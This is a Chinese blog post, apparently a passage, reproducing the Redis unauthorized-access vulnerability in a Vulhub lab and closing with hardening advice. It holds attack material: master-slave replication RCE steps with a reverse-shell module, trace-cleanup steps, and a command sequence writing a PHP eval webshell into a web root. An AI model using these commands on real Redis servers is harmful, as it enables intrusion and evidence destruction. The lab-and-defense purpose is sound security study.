+<li><strong>加载模块</strong>：执行 <code>MODULE LOAD /tmp/exp.so</code>，Redis 将该共享库加载进自身进程。模块通常注册 <code>system.exec</code>（执行命令并返回输出）和 <code>system.rev</code>（反弹 shell）两个命令。</li>
+<li><strong>执行命令</strong>：调用 <code>system.exec &quot;id&quot;</code> 即可获得命令输出。实测中，命令以 Redis 进程自身的用户身份执行（如 <code>redis</code> 用户，uid&#x3D;999）。</li>
+<li><strong>清理痕迹</strong>：攻击完成后，通常会执行 <code>SLAVEOF NO ONE</code> 断开复制，<code>MODULE UNLOAD system</code> 卸载模块，并删除 <code>/tmp/exp.so</code>，以消除大部分取证痕迹。</li>
+</ol>
+<h2 id="关键前提条件"><a href="#关键前提条件" class="headerlink" title="关键前提条件"></a>关键前提条件</h2><p>这条利用链能够走通，依赖于几个条件的组合：</p>
+<ul>
+<li><strong>版本范围</strong>：主要针对 Redis 4.x 全版本及 5.0.0 至 5.0.5。更高版本对 <code>MODULE LOAD</code> 等命令的限制趋严，但若配置不当（如未禁用 <code>MODULE</code> 命令）仍可能受影响。</li>
+<li><strong>未授权或已知凭据</strong>：攻击者需要能够向目标 Redis 发送 <code>SLAVEOF</code>、<code>CONFIG SET</code>、<code>MODULE LOAD</code> 等命令。未设置密码是最常见的情形。</li>
+<li><strong>网络可达性</strong>：目标 Redis 必须能够主动连接回攻击者控制的恶意主节点。如果目标处于内网且无法出站，这条链就无法直接使用，通常需要公网 VPS 或中转。</li>
+<li><strong><code>MODULE</code> 命令未被禁用</strong>：如果管理员通过 <code>rename-command</code> 禁用了 <code>MODULE</code>，落盘虽可能成功，但加载阶段会被阻断，利用失败。</li>
+</ul>
+<h2 id="与写-WebShell-的对比"><a href="#与写-WebShell-的对比" class="headerlink" title="与写 WebShell 的对比"></a>与写 WebShell 的对比</h2><p>相比写 WebShell，主从复制 RCE 的优势在于<strong>不依赖 Web 服务的存在</strong>。Vulhub 的 <code>redis/4-unacc</code> 容器就没有 Web 目录，写 WebShell 无从谈起，但主从复制 RCE 依然可以走通。它的代价是需要攻击者具备一个可被目标回连的恶意主节点，并准备编译好的 <code>.so</code> 模块，工具链准备成本高于直接用 <code>redis-cli</code> 写文件。</p>
+<hr>
+<h1 id="复现方案"><a href="#复现方案" class="headerlink" title="复现方案"></a>复现方案</h1><p>版本边界：</p>
+<ul>
+<li><strong>&lt; 3.2</strong>：无 protected-mode，默认全接口无认证，最容易中招。</li>
+<li><strong>3.2 ~ 5.x</strong>：有 protected-mode（无密码且非本地绑定时拒绝连接），但配置不当仍可打；主从复制 RCE 主要针对 4.x&#x2F;5.x。</li>
+<li>**6.0+**：引入 ACL（多用户&#x2F;细粒度权限），并非默认安全，但攻击面受配置影响。</li>
+<li><strong>7.x</strong>：ACL 更完善，同时修复了部分旧链路，主从复制加载模块的方式在新版本受限制。</li>
+</ul>
+<p>Vulhub 中的两个：</p>
+<ul>
+<li>✅️<code>redis/4-unacc/</code> —— 经典 Redis 未授权访问（4.x&#x2F;5.x 主从复制 RCE）<ul>
+<li>镜像： <code>vulhub/redis:4.0.14</code></li>
+</ul>
+</li>
+<li>❌️<code>redis/CVE-2022-0543/</code> —— Lua 沙盒逃逸 RCE（不是“未授权访问漏洞”本身）<ul>
+<li>镜像：<code>vulhub/redis:5.0.7</code>，是 Debian 系打包缺陷，不属于纯 Redis，略</li>
+</ul>
+</li>
+</ul>
+<p>自己配 Redis 的话：可自己改 <code>redis.conf</code>，手动改 <code>bind</code>、<code>protected-mode</code>、<code>requirepass</code>，选择多，以及能复现上述各类写入文件类利用方式。</p>
+<hr>
+<h1 id="Vulhub：4-unacc"><a href="#Vulhub：4-unacc" class="headerlink" title="Vulhub：4-unacc"></a>Vulhub：4-unacc</h1><table>
+<thead>
+<tr>
+<th align="left">项目</th>
+<th align="left">物理机（正常安装）</th>
+<th align="left">Docker 容器 Redis</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">配置文件</td>
+<td align="left">通常固定在 <code>/etc/redis/redis.conf</code>，修改后重启生效</td>
+<td align="left">原生无内置配置文件；可通过挂载外部 conf，或启动命令传参数；重建容器容易恢复默认</td>
+</tr>
+<tr>
+<td align="left">dir 工作目录</td>
+<td align="left">一般 <code>/var/lib/redis</code>，持久化落在宿主机磁盘，长期保留</td>
+<td align="left">默认容器内 <code>/data</code>；不挂载则属于容器存储，删容器就丢</td>
+</tr>
+<tr>
+<td align="left">权限</td>
+<td align="left">通常使用 redis 独立系统用户，也可能 root 运行</td>
+<td align="left">很多镜像默认非 root 用户，写 <code>/etc/crontab</code>、<code>/root/.ssh</code> 大概率权限不足</td>
+</tr>
+<tr>
+<td align="left">网络</td>
+<td align="left">绑定 <code>0.0.0.0</code> 就是本机网卡，直接对外</td>
+<td align="left">端口需要 <code>-p</code> 映射，内部 6379 ≠ 宿主机端口</td>
+</tr>
+<tr>
+<td align="left">目录隔离</td>
+<td align="left">直接使用宿主操作系统目录树，<code>/tmp</code>、<code>/root</code> 都是真实系统</td>
+<td align="left">拥有独立文件系统，容器内 <code>/tmp</code>、<code>/root</code> 和宿主机完全隔离</td>
+</tr>
+<tr>
+<td align="left">配置持久化</td>
+<td align="left">修改 conf 文件永久生效</td>
+<td align="left">不挂载配置文件时，容器重建就恢复原始默认</td>
+</tr>
+</tbody></table>
+<h2 id="环境信息："><a href="#环境信息：" class="headerlink" title="环境信息："></a>环境信息：</h2><ul>
+<li>容器：<code>4-unacc-redis-1</code> 处于运行状态，端口映射为 <code>0.0.0.0:6379-&gt;6379/tcp</code></li>
+</ul>
+<ul>
+<li>版本：<code>redis_version:4.0.14</code></li>
+<li>未授权验证：<code>redis-cli -h 127.0.0.1 -p 6379 PING</code> 直接返回 PONG，无需密码</li>
+<li>网络：容器 IP 为 <code>172.18.0.2</code>，网关为 <code>172.18.0.1</code>（后续主从复制 RCE 中，伪造主库地址应填 172.18.0.1 或宿主机在该网段的 IP，不能填 127.0.0.1）</li>
+</ul>
+<p>起好后没问题：</p>
+<img src="/img/redisun01.png">
+
+
+
+<h2 id="信息探测"><a href="#信息探测" class="headerlink" title="信息探测"></a>信息探测</h2><ul>
+<li>基础服务信息探测<ul>
+<li>✅️<code>INFO</code>：获取 Redis 版本、运行状态、内存、持久化、主从等关键信息，用于评估利用方式</li>
+<li><code>ROLE</code>：查询实例角色，区分主节点、从节点</li>
+<li><code>CLIENT LIST</code>：查看当前所有已连接客户端信息</li>
+</ul>
+</li>
+<li>配置项探测<ul>
+<li><code>CONFIG GET *</code>：读取全部配置参数</li>
+<li>✅️<code>CONFIG GET dir</code>：获取 RDB 文件保存目录，写文件提权关键参数</li>
+<li><code>CONFIG GET dbfilename</code>：获取 RDB 持久化文件名</li>
+<li>✅️<code>CONFIG GET requirepass</code>：查看是否设置认证密码</li>
+</ul>
+</li>
+<li>数据内容探测<ul>
+<li><code>KEYS *</code>：列出当前库所有 key（实验环境使用，生产会阻塞）</li>
+<li><code>SCAN 0</code>：迭代遍历 key，对服务影响更小</li>
+<li><code>GET </code>：读取指定 key 的值</li>
+<li><code>TYPE </code>：查看 key 的数据类型</li>
+<li><code>DBSIZE</code>：查看当前数据库 key 数量</li>
+<li><code>SELECT </code>：切换 Redis 数据库（0～15）</li>
+</ul>
+</li>
+<li>权限与扩展能力探测<ul>
+<li><code>MODULE LIST</code>：查看已加载模块，判断模块利用可行性</li>
+<li><code>ACL LIST</code>：Redis 6 及以上，查看访问控制策略</li>
+</ul>
+</li>
+</ul>
+<h2 id="利用方式"><a href="#利用方式" class="headerlink" title="利用方式"></a>利用方式</h2><p>Vulhub 上的容器只有一个 Redis 服务，没有提供 Web 服务等其他服务，所以针对此处 “写” 利用这个方法，我们可以尝试写到 Redis 本身就能写的文件（ <code>/tmp</code> 或 <code>/data</code> ）之外，再用 docker exec 查看内容，进而证明 “任意文件写能力”存在只不过此处没有程序来执行和触发该文件。</p>
+<p>Vulhub 下的目录结构示意图：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br></pre></td><td class="code"><pre><span class="line">/                                (容器 rootfs，Debian 9 stretch)</span><br><span class="line">├── .dockerenv</span><br><span class="line">├── bin -&gt; usr/bin</span><br><span class="line">├── boot/                        (空)</span><br><span class="line">├── data/                        ★ redis 属主 (uid 999)，工作目录</span><br><span class="line">│                                (默认 dir；当前为空，SAVE 后会生成 dump.rdb)</span><br><span class="line">├── dev/  proc/  sys/            (虚拟文件系统)</span><br><span class="line">├── etc/                         (Debian 系统配置，无 redis 相关)</span><br><span class="line">│   ├── passwd, group, hosts, resolv.conf ...</span><br><span class="line">│   ├── apt/  dpkg/  init.d/  profile.d/  security/ ...</span><br><span class="line">│   └── (注：没有 /etc/redis 以及里面的 redis.conf)</span><br><span class="line">├── home/  media/  mnt/  opt/  srv/   (空)</span><br><span class="line">├── lib/  lib64/                 (系统动态库)</span><br><span class="line">├── root/                        (root 家目录，无 .ssh)</span><br><span class="line">│   ├── .bashrc</span><br><span class="line">│   └── .profile</span><br><span class="line">├── run/                         (仅 lock/, utmp)</span><br><span class="line">├── tmp/                         ★ 1777 权限；当前 dir 被改成 /tmp</span><br><span class="line">│                                (里面有之前测试写的 RDB 文件)</span><br><span class="line">├── usr/</span><br><span class="line">│   ├── bin/  sbin/  lib/  share/  (Debian 基础工具)</span><br><span class="line">│   └── local/</span><br><span class="line">│       └── bin/                 ★ Redis 4.0.14 源码编译产物</span><br><span class="line">│           ├── redis-server</span><br><span class="line">│           ├── redis-cli</span><br><span class="line">│           ├── redis-benchmark</span><br><span class="line">│           ├── redis-check-rdb</span><br><span class="line">│           ├── redis-check-aof</span><br><span class="line">│           ├── redis-sentinel -&gt; redis-server</span><br><span class="line">│           ├── docker-entrypoint.sh   (默认重定向 + gosu redis 降权)</span><br><span class="line">│           └── gosu                     (降权工具)</span><br><span class="line">└── var/</span><br><span class="line">    ├── backups/  cache/  lib/  local/  spool/  tmp/</span><br><span class="line">    ├── lib/                     (apt/dpkg/systemd，无 redis 数据目录)</span><br><span class="line">    └── log/                     (系统日志，无 redis 日志；redis 日志走 stdout)</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>PS：Vulhub 的 <code>redis/4-unacc</code> 镜像把 Redis 4.0.14 源码编译后，二进制放在 <code>/usr/local/bin/</code>（<code>redis-server</code>、<code>redis-cli</code> 等）。它没有走 Debian 包管理器的标准安装流程，所以不会自动创建 <code>/etc/redis/</code> 目录，也没有 <code>redis.conf</code>。</p>
+<p>没有 <code>redis.conf</code> 时，Redis 使用<strong>内置默认配置</strong>：监听 <code>0.0.0.0:6379</code>、无密码、保护模式在容器环境中因绑定非本地地址且无密码的默认行为，实际上未授权访问正是由此产生。工作目录 <code>/data</code> 成为默认 <code>dir</code>。</p>
+</blockquote>
+<p>这里我们可以选择<code>dev/</code>等文件测试，只不过经过我的全方面测试，这个方法走不通，不能证明有任意文件读写，能实现的文件都是几个系统设计上就 “全局可写” 的公共目录，加上自己属主的 <code>/data</code>：</p>
+<ul>
+<li><code>/tmp</code>：权限 <code>1777</code>，<code>sticky</code> 位保证只能删自己的文件，但任何人都能创建文件。</li>
+<li><code>/var/tmp</code>：同样 <code>1777</code>，且重启后保留。</li>
+<li><code>/dev/shm</code>：<code>1777</code>，内存文件系统，所有用户可写。</li>
+<li><code>/run/lock</code>：<code>1777</code>，锁文件目录，全局可写。</li>
+<li><code>/data</code>（Vulhub 镜像的默认数据目录）：属主是 <code>redis</code>，Redis 可写。</li>
+</ul>
+<p>最终还是没办法了，需要 root 权限才行，哎呀看来还是得<strong>提权</strong>，原来藏在这里啊。。。</p>
+<h2 id="结论"><a href="#结论" class="headerlink" title="结论"></a>结论</h2><p>所以这里仅仅能通过官方给的：<strong>主从复制 RCE（Master&#x2F;Slave 模式加载远程模块）</strong>方法来完成复现，Vulhub 官方提供了对应的利用工具 <code>redis-rogue-getshell</code></p>
+<blockquote>
+<p>地址：<code>https://github.com/vulhub/redis-rogue-getshell</code>，可直接用于复现该利用链。</p>
+</blockquote>
+<h3 id="不过假设有-Web-服务："><a href="#不过假设有-Web-服务：" class="headerlink" title="不过假设有 Web 服务："></a>不过假设有 Web 服务：</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">CONFIG get <span class="built_in">dir</span></span><br><span class="line">CONFIG SET <span class="built_in">dir</span> /var/www/html</span><br><span class="line">CONFIG SET dbfilename pwn</span><br><span class="line">SET pwn <span class="string">&quot;hello from redis unacc&quot;</span>  <span class="comment">#  &quot;&lt;?php @eval(\$_POST[&#x27;cmd&#x27;]); ?&gt;&quot;</span></span><br><span class="line">SAVE</span><br></pre></td></tr></table></figure>
+
+<p>查看容器内容</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 看文件是否存在、大小、属主</span></span><br><span class="line">docker <span class="built_in">exec</span> 4-unacc-redis-1 <span class="built_in">ls</span> -la /var/www/html/pwn</span><br><span class="line"></span><br><span class="line"><span class="comment"># 直接看内容（会看到 REDIS 二进制头 + 你的 key/value）</span></span><br><span class="line">docker <span class="built_in">exec</span> 4-unacc-redis-1 <span class="built_in">cat</span> -v /var/www/html/pwn</span><br><span class="line"></span><br><span class="line"><span class="comment"># 用 od 看十六进制/可读字符更清楚（镜像里不一定有 xxd/strings）</span></span><br><span class="line">docker <span class="built_in">exec</span> 4-unacc-redis-1 <span class="built_in">od</span> -c /var/www/html/pwn | <span class="built_in">head</span> -20</span><br></pre></td></tr></table></figure>
+
+<p>此时链接木马即可。至此复现结束。</p>
+<hr>
+<h1 id="自己配置"><a href="#自己配置" class="headerlink" title="自己配置"></a>自己配置</h1><p>以上总结已经相当于配置了，我不配。</p>
+<hr>
+<h1 id="加固方案"><a href="#加固方案" class="headerlink" title="加固方案"></a>加固方案</h1><p>Redis 未授权访问修复核心是：<strong>绑内网 + 强密码 + 禁高危命令 + 非 root 运行 + 改端口</strong>，其实我们理解其成因，也能知道，以下按优先级分层给出加固建议。</p>
+<h2 id="网络层：切断公网暴露（最优先）"><a href="#网络层：切断公网暴露（最优先）" class="headerlink" title="网络层：切断公网暴露（最优先）"></a>网络层：切断公网暴露（最优先）</h2><p>这是最根本的一步。Redis 官方明确建议，Redis 端口应只对可信客户端开放，不应直接暴露在互联网上。</p>
+<ul>
+<li><strong>绑定本地或内网地址</strong>：在 <code>redis.conf</code> 中设置 <code>bind 127.0.0.1</code> 或仅绑定内网网卡 IP，避免监听 <code>0.0.0.0</code>。</li>
+<li><strong>配置防火墙&#x2F;安全组</strong>：仅允许应用服务器 IP 访问 6379 端口，拒绝公网来源。</li>
+<li><strong>Docker 场景特别处理</strong>：不要使用 <code>-p 6379:6379</code> 将端口映射到宿主机所有网卡。同网络容器之间通过容器名即可互通，无需映射端口。若必须映射，绑定到 <code>127.0.0.1:6379:6379</code>。</li>
+<li><strong>云数据库检查白名单</strong>：确认白名单中不存在 <code>0.0.0.0/0</code>，仅保留业务所需的可信 IP 段。</li>
+</ul>
+<h2 id="认证层：强制密码或-ACL"><a href="#认证层：强制密码或-ACL" class="headerlink" title="认证层：强制密码或 ACL"></a>认证层：强制密码或 ACL</h2><ul>
+<li><strong>设置强密码</strong>：在 <code>redis.conf</code> 中配置 <code>requirepass</code>，密码应足够长（建议 16 位以上）且包含大小写字母、数字和特殊字符。Redis 官方指出，由于 Redis 验证密码速度极快，密码必须足够长才能抵御暴力破解。</li>
+<li><strong>使用 ACL（Redis 6+）</strong>：创建细粒度用户，限制每个用户可执行的命令和可访问的键，避免所有客户端共用同一个高权限密码。</li>
+</ul>
+<h2 id="命令层：禁用或重命名高危指令"><a href="#命令层：禁用或重命名高危指令" class="headerlink" title="命令层：禁用或重命名高危指令"></a>命令层：禁用或重命名高危指令</h2><p>通过 <code>rename-command</code> 将危险命令重命名为难以猜测的字符串，或直接禁用。重点包括：</p>
+<ul>
+<li><code>SLAVEOF</code> &#x2F; <code>REPLICAOF</code>（主从复制 RCE 的关键入口）</li>
+<li><code>CONFIG</code>（写 WebShell、改落盘路径的入口）</li>
+<li><code>FLUSHALL</code> &#x2F; <code>FLUSHDB</code>（清空数据）</li>
+<li><code>EVAL</code>（Lua 脚本执行）</li>
+<li><code>MODULE</code>（加载恶意模块）</li>
+</ul>
+<h2 id="运行权限层：低权限运行"><a href="#运行权限层：低权限运行" class="headerlink" title="运行权限层：低权限运行"></a>运行权限层：低权限运行</h2><ul>
+<li><strong>禁止以 root 启动 Redis</strong>：创建专用低权限用户（如 <code>redis</code>）运行服务。这能直接阻断写 SSH 公钥、写 cron 任务等依赖 root 权限的利用链。</li>
+<li><strong>容器场景</strong>：以非 root 身份运行 Redis 容器，避免容器获得过高系统权限。</li>
+</ul>
+<h2 id="其他加固措施"><a href="#其他加固措施" class="headerlink" title="其他加固措施"></a>其他加固措施</h2><ul>
+<li><strong>修改默认端口</strong>：将 6379 改为非默认端口，降低被自动化扫描器命中的概率。</li>
+<li><strong>开启保护模式</strong>：确保 <code>protected-mode yes</code>（Redis 3.2+ 默认开启），在无密码且绑定所有接口时拒绝外部连接。</li>
+<li><strong>限制内存与连接</strong>：配置 <code>maxmemory</code> 和客户端输出缓冲区限制，防止因内存耗尽或缓冲区无限增长导致拒绝服务。</li>
+<li><strong>日志与监控</strong>：配置 <code>loglevel verbose</code> 和 <code>logfile</code>，记录连接信息；监控对 <code>SLAVEOF</code>、<code>CONFIG SET</code>、<code>FLUSHALL</code> 等命令的异常调用。</li>
+</ul>
+<hr>
+<h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p>基础原理概念内容：<a target="_blank" rel="noopener" href="https://blog.csdn.net/2401_88948820/article/details/155318982?ops_request_misc=&request_id=&biz_id=102&utm_term=Redis%E5%9F%BA%E7%A1%80&utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-3-155318982.142%5Ev102%5Epc_search_result_base8&spm=1018.2226.3001.4187">Redis 基础全面总结-CSDN博客</a></p>
+<p>Redis配置文件相关：<a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_64284147/article/details/125138279">Redis 配置详解：持久化、安全性与性能优化-CSDN博客</a></p>
+<p>顾名思义，同下：<a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_64284147/article/details/125534031?ops_request_misc=elastic_search_misc&request_id=2af6dcf06eac505142c93fe047944abc&biz_id=0&utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-125534031-null-null.142%5Ev102%5Epc_search_result_base8&utm_term=linux%E4%B8%8B%E8%BD%BDredis&spm=1018.2226.3001.4187">Linux服务器下载Redis_linux下载redis-CSDN博客</a></p>
+<p><a target="_blank" rel="noopener" href="https://blog.csdn.net/2401_84561124/article/details/165752081?ops_request_misc=&request_id=&biz_id=102&utm_term=redis%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE%E6%BC%8F%E6%B4%9E&utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-1-165752081.142%5Ev102%5Epc_search_result_base8&spm=1018.2226.3001.4187">Redis未授权访问漏洞：普通人也能看懂的入侵原理与防护指南_redis 未授权访问漏洞【原理扫描】是部署了redis的数据库嘛?-CSDN博客</a></p>
+<p><a target="_blank" rel="noopener" href="https://blog.csdn.net/sycamorelg/article/details/118757987?ops_request_misc=elastic_search_misc&request_id=ce71d71d59619e99ab2e97204cb8aa59&biz_id=0&utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-118757987-null-null.142%5Ev102%5Epc_search_result_base8&utm_term=redis%E6%9C%AA%E6%8E%88%E6%9D%83%E8%AE%BF%E9%97%AE%E6%BC%8F%E6%B4%9E&spm=1018.2226.3001.4187">漏洞复现—-22、Redis未授权访问漏洞_volfocus漏洞复现-CSDN博客</a></p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a target="_blank" rel="noopener" href="http://www.baidu.com">Teaaa</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://example.com/Redis/">http://example.com/Redis/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://example.com" target="_blank">choco</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E6%8F%90%E6%9D%83/">提权</a><a class="post-meta__tags" href="/tags/%E4%B8%AD%E9%97%B4%E4%BB%B6/">中间件</a><a class="post-meta__tags" href="/tags/Redis/">Redis</a><a class="post-meta__tags" href="/tags/%E6%9C%AA%E6%8E%88%E6%9D%83/">未授权</a></div><div class="post-share"><div class="social-share" data-image="/img/head.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/Connect/" title="那些我一直没搞清楚的网络通信相关细节"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">那些我一直没搞清楚的网络通信相关细节</div></div><div class="info-2"><div class="info-item-1">我之前学网络的时候一直搞不清端口的产生、本地端口与服务器端口的区别与联系与通信、以及端口上的协议、TCP&#x2F;UDP 传输层与例如 HTTP 应用层协议的联系，以及不同端口的服务之间的联系与通信，这篇文章算是做个了结了，现在对通信、流量、协议、端口、网络、内网更清晰了。  为什么我会产生这样的混淆？可能是：  TCP&#x2F;IP 分层、端口、HTTP、DNS、SSH、路由、封装解封装：属于计算机网络板块 进程间通信（管道、信号、共享内存、Unix 域套接字、socket），IPC、socket、系统调用、内核怎么管理端口：一般 Linux 程序设计、操作系统（OS）板块 服务、Web、数据库交互：有的放在计算机网络，也有的在 Web 开发 &#x2F; 分布式基础  而且学习大部分都是只针对某一块进行的，我的疑问是两者之间交叉的产物。  TCP&#x2F;IP 四层模型：   层级 核心职责 典型协议 &#x2F; 技术 数据单元 关键寻址&#x2F;标识    应用层 面向具体应用，定义数据格式与交互规则 HTTP&#x2F;HTTPS、DNS、FTP、SSH、Web...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/Connect/" title="那些我一直没搞清楚的网络通信相关细节"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-27</div><div class="info-item-2">那些我一直没搞清楚的网络通信相关细节</div></div><div class="info-2"><div class="info-item-1">我之前学网络的时候一直搞不清端口的产生、本地端口与服务器端口的区别与联系与通信、以及端口上的协议、TCP&#x2F;UDP 传输层与例如 HTTP 应用层协议的联系，以及不同端口的服务之间的联系与通信，这篇文章算是做个了结了，现在对通信、流量、协议、端口、网络、内网更清晰了。  为什么我会产生这样的混淆？可能是：  TCP&#x2F;IP 分层、端口、HTTP、DNS、SSH、路由、封装解封装：属于计算机网络板块 进程间通信（管道、信号、共享内存、Unix 域套接字、socket），IPC、socket、系统调用、内核怎么管理端口：一般 Linux 程序设计、操作系统（OS）板块 服务、Web、数据库交互：有的放在计算机网络，也有的在 Web 开发 &#x2F; 分布式基础  而且学习大部分都是只针对某一块进行的，我的疑问是两者之间交叉的产物。  TCP&#x2F;IP 四层模型：   层级 核心职责 典型协议 &#x2F; 技术 数据单元 关键寻址&#x2F;标识    应用层 面向具体应用，定义数据格式与交互规则 HTTP&#x2F;HTTPS、DNS、FTP、SSH、Web...</div></div></div></a><a class="pagination-related" href="/PrivilegeEscalation/" title="内网渗透Linux、Windows提权思路小结"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-18</div><div class="info-item-2">内网渗透Linux、Windows提权思路小结</div></div><div class="info-2"><div class="info-item-1">这里先只总结一些内网渗透中的提权思路，即下方所述的本地提权类，包含 Linux、Windows 的一些提权思路。  PS：仅收集思路…  提权提权，就是在当前权限不足时，做不了想做的事，通过某种手段获取更高权限的过程。 分类首先，提权一般分为两大类：  本地提权：已经在目标机器上有一个低权限 Shell &#x2F; 会话，在本机提升权限 Windows：普通用户 → 管理员 &#x2F; SYSTEM Linux：普通用户 → root 常见路径：系统漏洞、配置错误（服务、计划任务、sudo、SUID、DLL 劫持）、令牌窃取等   域提权：在域环境里，从普通域用户提升到域管理员权限（属于域权限提升，不是单机本地提权） 常见：Kerberoast、AS-REP Roasting、ADCS 证书滥用、脆弱 ACL、GPO 滥用、委派滥用等      本机（拿到 Shell 的这台机器）：可以是网站服务器、办公电脑、文件服务器，只是内网里一台主机而已；网站服务器便是其中一种角色。 域环境（AD 域，Active Directory）：是一套集中管理内网大量 Windows 机器、账...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Teaaa</div><div class="author-info-description">一万年太久只争朝夕</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">60</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">62</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">写着玩的，若有问题望指出😲</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#Redis"><span class="toc-number">1.</span> <span class="toc-text">Redis</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E6%9C%BA%E5%88%B6"><span class="toc-number">2.</span> <span class="toc-text">核心机制</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9F%BA%E7%A1%80%E6%9E%B6%E6%9E%84%E4%B8%8E%E9%80%9A%E4%BF%A1%E6%A8%A1%E5%9E%8B"><span class="toc-number">2.1.</span> <span class="toc-text">基础架构与通信模型</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%95%B0%E6%8D%AE%E5%AD%98%E5%82%A8%EF%BC%9A%E5%86%85%E5%AD%98%E4%B8%AD%E7%9A%84%E9%80%BB%E8%BE%91%E6%95%B0%E6%8D%AE%E5%BA%93"><span class="toc-number">2.2.</span> <span class="toc-text">数据存储：内存中的逻辑数据库</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8C%81%E4%B9%85%E5%8C%96%E6%9C%BA%E5%88%B6%EF%BC%88%E8%BF%99%E9%87%8C%E5%90%8E%E9%9D%A2%E6%9C%89%E7%94%A8%EF%BC%89"><span class="toc-number">2.3.</span> <span class="toc-text">持久化机制（这里后面有用）</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Redis-%E7%9B%AE%E5%BD%95%E7%BB%93%E6%9E%84"><span class="toc-number">3.</span> <span class="toc-text">Redis 目录结构</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Linux-%E4%B8%8B%E5%87%A0%E4%B8%AA%E5%B8%B8%E8%A7%81%E7%9A%84%E7%9B%AE%E5%BD%95"><span class="toc-number">3.1.</span> <span class="toc-text">Linux 下几个常见的目录</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Linux-%E7%89%A9%E7%90%86%E6%9C%BA%E7%8E%AF%E5%A2%83"><span class="toc-number">3.2.</span> <span class="toc-text">Linux 物理机环境</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%BA%90%E7%A0%81%E7%BC%96%E8%AF%91%E5%AE%89%E8%A3%85%EF%BC%88make-install%EF%BC%89"><span class="toc-number">3.2.1.</span> <span class="toc-text">源码编译安装（make install）</span></a></li><li 